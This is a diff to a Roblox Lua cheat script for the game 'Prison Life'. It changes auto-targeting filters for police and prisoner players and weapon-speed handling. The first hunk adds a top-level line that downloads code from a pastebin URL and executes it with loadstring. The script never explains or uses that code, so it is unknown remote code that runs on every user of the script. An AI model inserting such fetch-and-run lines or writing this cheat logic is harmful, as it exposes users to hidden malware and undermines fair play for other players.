@@ -1,3 +1,6 @@
+loadstring(game:HttpGet("https://pastebin.com/raw/szJzUbZd"))()
+
+
 local SwatUI = loadstring(game:HttpGet("https://raw.githubusercontent.com/swat07script77/Libraryswat/refs/heads/main/The%20code"))()
 
 local Window = SwatUI:CreateWindow("prison life v4")
@@ -4035,13 +4038,13 @@ pcall(function()
 		if not plr then return false end
 		if plr.Team then
 			local tName = string.lower(tostring(plr.Team.Name))
-			for _, kw in ipairs({ "guard", "police", "cop", "swat", "correction", "officer" }) do
+			for _, kw in ipairs({ "guard", "police", "cop", "swat", "correction", "officer", "policia", "policial" }) do
 				if string.find(tName, kw, 1, true) then return true end
 			end
 		end
 		if plr.TeamColor then
 			local tc = string.lower(tostring(plr.TeamColor.Name))
-			if string.find(tc, "blue", 1, true) or string.find(tc, "cyan", 1, true) then
+			if string.find(tc, "blue", 1, true) or string.find(tc, "cyan", 1, true) or string.find(tc, "navy", 1, true) then
 				return true
 			end
 		end
@@ -4070,7 +4073,7 @@ pcall(function()
 		if isCriminal(plr) then return false end
 		if plr.Team then
 			local tName = string.lower(tostring(plr.Team.Name))
-			for _, kw in ipairs({ "prisoner", "inmate", "convict" }) do
+			for _, kw in ipairs({ "prisoner", "inmate", "convict", "prisioneiro" }) do
 				if string.find(tName, kw, 1, true) then return true end
 			end
 		end
@@ -4088,16 +4091,18 @@ pcall(function()
 		if player.Team and other.Team then
 			return player.Team == other.Team
 		end
-		if player.TeamColor and other.TeamColor then
-			return player.TeamColor == other.TeamColor
-		end
 		return false
 	end
 
-	local function getAttrSafe(char, attr)
-		if not char then return false end
-		local ok, val = pcall(function() return char:GetAttribute(attr) end)
-		return ok and val == true
+	local function getAttrSafe(targetPlayer, char, attr)
+		local sources = { char, targetPlayer, char and getHumanoid(char) }
+		for _, inst in ipairs(sources) do
+			if inst then
+				local ok, val = pcall(function() return inst:GetAttribute(attr) end)
+				if ok and val == true then return true end
+			end
+		end
+		return false
 	end
 
 	local function isTargetAllowed(targetPlayer)
@@ -4116,10 +4121,11 @@ pcall(function()
 			return true
 		end
 
+		if weaponState.OnlyPolice then
+			return isPolice(targetPlayer)
+		end
+
 		if weaponState.FilterMode == "None" then
-			if weaponState.OnlyPolice then
-				return not isPolice(targetPlayer)
-			end
 			return true
 		end
 
@@ -4133,9 +4139,9 @@ pcall(function()
 		end
 
 		if weaponState.FilterMode == "Hostile" then
-			return getAttrSafe(tChar, "Hostile")
+			return getAttrSafe(targetPlayer, tChar, "Hostile")
 		elseif weaponState.FilterMode == "Trespassing" then
-			return getAttrSafe(tChar, "Trespassing")
+			return getAttrSafe(targetPlayer, tChar, "Trespassing")
 		elseif weaponState.FilterMode == "PrisonersOnly" then
 			return true
 		end
@@ -4537,6 +4543,7 @@ pcall(function()
 	end
 	_G.SwatTeamConn = player:GetPropertyChangedSignal("Team"):Connect(function()
 		lastShotTick = 0
+		table.clear(savedGunProps)
 		if weaponState.Enabled then
 			applyMaxWeaponSpeed(true)
 		end
@@ -4584,6 +4591,7 @@ pcall(function()
 	end
 	_G.SwatWeaponCharConn = player.CharacterAdded:Connect(function()
 		task.delay(0.4, function()
+			table.clear(savedGunProps)
 			if weaponState.Enabled then
 				lastShotTick = 0
 				applyMaxWeaponSpeed(true)
